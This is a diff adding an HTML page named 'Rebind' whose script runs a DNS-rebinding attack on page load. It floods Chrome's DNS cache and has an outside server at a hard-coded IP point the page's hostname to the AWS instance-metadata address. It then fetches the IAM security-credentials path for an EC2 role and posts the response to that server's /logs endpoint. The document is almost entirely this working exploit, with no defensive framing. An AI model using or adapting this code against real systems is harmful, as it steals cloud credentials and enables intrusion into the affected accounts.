@@ -1,0 +1,92 @@
+<!doctype html>
+<html lang="en">
+<head>
+    <title>Rebind</title>
+</head>
+<body>
+<p>Rebind</p>
+<script src="js/p-limit.js"></script>
+<script>
+  const TIMEOUT = 1000 * 60 * 10;
+  const SERVER_URL = "http://35.209.221.124:" + location.port || 80;
+  const TARGET_URL = "//" + location.host + "/latest/meta-data/iam/security-credentials/ec2-s3-role";
+
+  const nop = () => {
+  };
+
+  const flushChromeDns = async () => {
+    const promises = [];
+    const currentTimeMs = Date.now();
+    const limit = pLimit(500);
+
+    for (let i = currentTimeMs; i < currentTimeMs + 5000; i++) {
+      const promise = limit(() => {
+        return fetch(`//a---${i}.${location.host}`).catch(nop);
+      });
+      promises.push(promise);
+    }
+    await Promise.all(promises);
+  };
+
+  const updateDnsRecords = async dnsRecord => {
+    try {
+      await fetch(SERVER_URL + "/dns-records", {
+        method: "PUT",
+        headers: { "content-type": "application/json" },
+        body: JSON.stringify(dnsRecord)
+      })
+    } catch (error) {
+      console.error("Cannot update dns records", error);
+    }
+  };
+
+  const getResponseHeaders = response => {
+    const headers = [];
+    for(let entry of response.headers.entries()) {
+      headers.push(entry);
+    }
+    return headers;
+  };
+
+  const saveResponse = async response => {
+    const responseBody = await response.text();
+    console.log(responseBody);
+    const responseHeaders = getResponseHeaders(response);
+
+    await fetch(SERVER_URL + "/logs", {
+      method: "POST",
+      headers: { "content-type": "application/json" },
+      body: JSON.stringify({
+        url: response.url,
+        status: response.status,
+        redirected: response.redirected,
+        headers: responseHeaders,
+        body: responseBody
+      }),
+    });
+  };
+
+  const main = async () => {
+    await flushChromeDns();
+    await updateDnsRecords({
+      domain: location.hostname,
+      ip: "169.254.169.254"
+    });
+    const response = await fetch(TARGET_URL);
+    await saveResponse(response);
+  };
+
+  setTimeout(() => window.close(), TIMEOUT);
+
+  (async () => {
+    try {
+      await main();
+    } catch (error) {
+      console.error(error);
+    } finally {
+      window.close();
+    }
+  })();
+</script>
+</body>
+</html>
